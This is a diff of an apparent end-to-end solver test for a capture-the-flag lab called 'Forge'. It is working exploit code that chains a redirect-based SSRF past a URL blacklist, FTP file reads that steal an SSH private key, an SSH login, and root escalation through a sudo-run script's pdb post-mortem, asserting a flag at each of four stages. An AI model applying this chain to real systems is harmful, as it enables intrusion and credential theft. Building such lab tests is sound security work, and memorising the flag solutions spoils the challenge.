@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""Network-only Forge acceptance: redirect SSRF -> FTP read -> SSH -> real PDB."""
+"""Network-only Forge acceptance: SSRF Flag -> FTP Flag/key -> SSH Flag -> root PDB Flag."""
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from urllib.parse import urlsplit, parse_qs, quote
 from threading import Thread
@@ -11,6 +11,8 @@ import requests
 import paramiko
 
 TARGET = os.environ.get("TARGET_URL", "http://forge-target").rstrip("/")
+EXPECTED_SSRF = os.environ["EXPECTED_SSRF_FLAG"]
+EXPECTED_FTP = os.environ["EXPECTED_FTP_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
 CALLBACK_PORT = 9000
@@ -22,9 +24,10 @@ class Redirector(BaseHTTPRequestHandler):
         path = urlsplit(self.path)
         if path.path == "/announcements":
             location = "http://admin.forge.test/announcements"
-        elif path.path == "/ftp":
+        elif path.path in {"/ftp", "/key"}:
             query = parse_qs(path.query)
-            filename = query.get("file", ["user.txt"])[0]
+            default_file = "ftp.txt" if path.path == "/ftp" else "backup/ssh_key"
+            filename = query.get("file", [default_file])[0]
             ftp_url = f"ftp://{REDIRECT_USER}:{REDIRECT_PASS}@127.0.0.1/{filename}"
             location = "http://admin.forge.test/upload?u=" + quote(ftp_url, safe=":/@")
         else:
@@ -44,7 +47,7 @@ def start_redirector():
     return server
 
 def public_upload(url):
-    response = requests.post(TARGET + "/upload", data={"url": url}, timeout=20)
+    response = requests.post(TARGET + "/upload", data={"url": url, "remote": "1"}, timeout=20)
     assert response.status_code == 200, response.text[:800]
     match = re.search(r'href="(/uploads/[^"]+)"', response.text)
     assert match, "upload response did not contain a stored result URL"
@@ -75,22 +78,24 @@ def main():
         assert upload_page.status_code == 200 and "Upload from URL" in upload_page.text
         direct_admin = requests.get(TARGET + "/announcements", headers={"Host": "admin.forge.test"}, timeout=10)
         assert direct_admin.status_code == 403, f"admin vhost should reject non-loopback clients, got {direct_admin.status_code}"
-        blocked = requests.post(TARGET + "/upload", data={"url": "http://localhost/"}, timeout=10)
+        blocked = requests.post(TARGET + "/upload", data={"url": "http://localhost/", "remote": "1"}, timeout=10)
         assert blocked.status_code == 400 and "blacklisted" in blocked.text.lower()
-        print("PASS: public gallery, URL import and direct blacklist check", flush=True)
+        print("PASS: public gallery, local/remote upload modes, direct admin denial and URL blacklist", flush=True)
 
         announcements = public_upload(f"http://forge-player:{CALLBACK_PORT}/announcements")
         assert "Admin Portal" in announcements or "Announcements" in announcements
+        ssrf_flag = re.search(r"TTP\{[a-z2-7]{16}\}", announcements)
+        assert ssrf_flag and ssrf_flag.group(0) == EXPECTED_SSRF, "first-stage internal announcement Flag mismatch"
         credential = re.search(r"user:([A-Za-z0-9!@#$%^&*_-]+)", announcements)
         assert credential, "internal announcements did not disclose FTP credentials"
         REDIRECT_USER, REDIRECT_PASS = "user", credential.group(1)
-        print("PASS: real requests redirect-following reaches localhost-only admin vhost", flush=True)
+        print("PASS: real redirect SSRF reaches localhost-only admin vhost and retrieves first-stage Flag", flush=True)
 
-        user_flag = public_upload(f"http://forge-player:{CALLBACK_PORT}/ftp?file=user.txt").strip()
-        assert user_flag == EXPECTED_USER, f"FTP User Flag mismatch: {user_flag!r}"
-        private_key = public_upload(f"http://forge-player:{CALLBACK_PORT}/ftp?file=.ssh%2Fid_rsa")
+        ftp_flag = public_upload(f"http://forge-player:{CALLBACK_PORT}/ftp?file=ftp.txt").strip()
+        assert ftp_flag == EXPECTED_FTP, f"FTP stage Flag mismatch: {ftp_flag!r}"
+        private_key = public_upload(f"http://forge-player:{CALLBACK_PORT}/key?file=backup%2Fssh_key")
         assert "BEGIN OPENSSH PRIVATE KEY" in private_key
-        print("PASS: admin urllib FTP handler retrieves exact User Flag and SSH private key", flush=True)
+        print("PASS: real urllib FTP handler retrieves second-stage Flag and SSH key backup", flush=True)
 
         key = paramiko.Ed25519Key.from_private_key(StringIO(private_key))
         ssh = paramiko.SSHClient()
@@ -98,8 +103,8 @@ def main():
         ssh.connect("forge-target", username="user", pkey=key, timeout=10, allow_agent=False, look_for_keys=False)
         _stdin, stdout, _stderr = ssh.exec_command("cat /home/user/user.txt", timeout=10)
         ssh_user_flag = stdout.read().decode().strip()
-        assert ssh_user_flag == EXPECTED_USER
-        print("PASS: retrieved key authenticates to the real OpenSSH user account", flush=True)
+        assert ssh_user_flag == EXPECTED_USER, f"SSH foothold Flag mismatch: {ssh_user_flag!r}"
+        print("PASS: recovered key authenticates to real OpenSSH user and yields third Flag", flush=True)
 
         channel = ssh.get_transport().open_session()
         channel.get_pty()
@@ -119,8 +124,8 @@ def main():
         text = root_output.decode("utf-8", "replace")
         found = re.search(r"TTP\{[a-z2-7]{16}\}", text)
         assert found and found.group(0) == EXPECTED_ROOT, "root PDB did not reveal the exact Root Flag"
-        print("PASS: sudo remote-manage exception enters real root pdb.post_mortem and reveals exact Root Flag", flush=True)
-        print("Forge single-target SSRF -> FTP -> SSH -> PDB E2E: PASS", flush=True)
+        print("PASS: sudo remote-manage exception enters real root pdb.post_mortem and reveals fourth Flag", flush=True)
+        print("Forge four-stage single-target E2E: PASS", flush=True)
         tunnel.close()
         channel.close()
         ssh.close()
